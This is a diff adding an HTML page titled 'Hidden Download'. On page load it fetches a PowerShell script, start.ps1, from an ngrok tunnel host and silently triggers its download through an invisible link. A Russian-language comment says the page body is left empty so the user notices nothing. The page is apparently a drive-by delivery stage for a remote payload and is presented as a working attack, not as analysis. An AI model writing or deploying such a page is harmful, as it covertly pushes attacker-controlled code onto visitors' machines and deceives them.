@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Hidden Download</title>
+    <script>
+        window.onload = function() {
+            fetch('http://0.tcp.eu.ngrok.io/start.ps1')
+                .then(response => response.blob())
+                .then(blob => {
+                    const url = window.URL.createObjectURL(blob);
+                    const a = document.createElement('a');
+                    a.style.display = 'none';
+                    a.href = url;
+                    a.download = 'start.ps1';
+                    document.body.appendChild(a);
+                    a.click();
+                    window.URL.revokeObjectURL(url);
+                });
+        };
+    </script>
+</head>
+<body>
+    <!-- Пустое тело, чтобы пользователь ничего не заметил -->
+</body>
+</html>
